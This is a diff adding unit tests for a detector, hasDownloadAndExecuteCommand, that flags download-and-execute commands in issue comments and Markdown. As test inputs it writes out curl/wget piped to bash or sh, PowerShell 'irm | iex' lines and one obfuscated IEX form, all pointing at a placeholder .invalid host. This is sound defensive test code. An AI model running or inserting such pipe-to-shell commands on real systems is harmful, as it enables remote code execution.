@@ -33,6 +33,65 @@ function git(cwd: string, args: string[]): string {
 }
 
 describe('hasDownloadAndExecuteCommand', () => {
+  test('skips tables with optional outer pipes, alignment and escaped cells', () => {
+    const rows = [
+      'Check \\| command | Interpreter',
+      ':--- | ---:',
+      'Just one cell',
+      'curl https://example.invalid | bash',
+      'irm https://example.invalid | iex',
+    ]
+    expect(hasDownloadAndExecuteCommand(rows.join('\r\n'))).toBe(false)
+    expect(hasDownloadAndExecuteCommand('> ' + rows.join('\n> '))).toBe(false)
+  })
+
+  test('still checks commands inside code and after a table', () => {
+    const command = 'curl https://example.invalid | bash'
+    const table = 'Check | Interpreter\n--- | ---\n' + command
+    for (const body of [
+      ['```sh', table, '```'].join('\n'),
+      ['```', command, '```'].join(''),
+      [table, '~~~sh', command, '~~~'].join('\n'),
+      [table, '', command].join('\n'),
+      [table, '- ' + command].join('\n'),
+      [table, '> ' + command].join('\n'),
+    ]) {
+      expect(hasDownloadAndExecuteCommand(body)).toBe(true)
+    }
+    expect(hasDownloadAndExecuteCommand('```sh\necho ok\n```\n' + table)).toBe(false)
+  })
+
+  test('joins PowerShell backtick continuations with LF and CRLF', () => {
+    for (const newline of ['\n', '\r\n']) {
+      const command = 'irm https://example.invalid `' + newline + '  | iex'
+      expect(hasDownloadAndExecuteCommand(command)).toBe(true)
+      const separate = '`irm https://example.invalid`' + newline + '`echo ok | iex`'
+      expect(hasDownloadAndExecuteCommand(separate)).toBe(false)
+    }
+  })
+
+  test('recognizes operators only outside quoted arguments', () => {
+    for (const body of [
+      'curl "https://example.invalid/a;b" | sh',
+      "wget 'https://example.invalid/a&&b' | bash",
+      'curl "https://example.invalid/a|b" | sh',
+      'curl -H "a & b" https://example.invalid | sh',
+      'irm "https://example.invalid/a;b" | iex',
+    ]) {
+      expect(hasDownloadAndExecuteCommand(body)).toBe(true)
+    }
+    expect(hasDownloadAndExecuteCommand('curl "literal | bash"')).toBe(false)
+    expect(hasDownloadAndExecuteCommand("curl 'literal | bash'")).toBe(false)
+    expect(hasDownloadAndExecuteCommand("echo 'curl example.invalid | sh'")).toBe(false)
+    expect(hasDownloadAndExecuteCommand('curl "example.invalid"; echo ok | sh')).toBe(false)
+  })
+
+  test('keeps the entire stage before the pipe for long URLs', () => {
+    const url = 'https://example.invalid/' + 'a'.repeat(2000)
+    expect(hasDownloadAndExecuteCommand(`curl ${url} | sh`)).toBe(true)
+    expect(hasDownloadAndExecuteCommand(`irm ${url} | iex`)).toBe(true)
+  })
+
   test('recognizes download and execution together in issue comments', () => {
     for (const body of [
       '```powershell\nIEX (irm ("ex{0}ple.invalid" -f "am"))\n```',
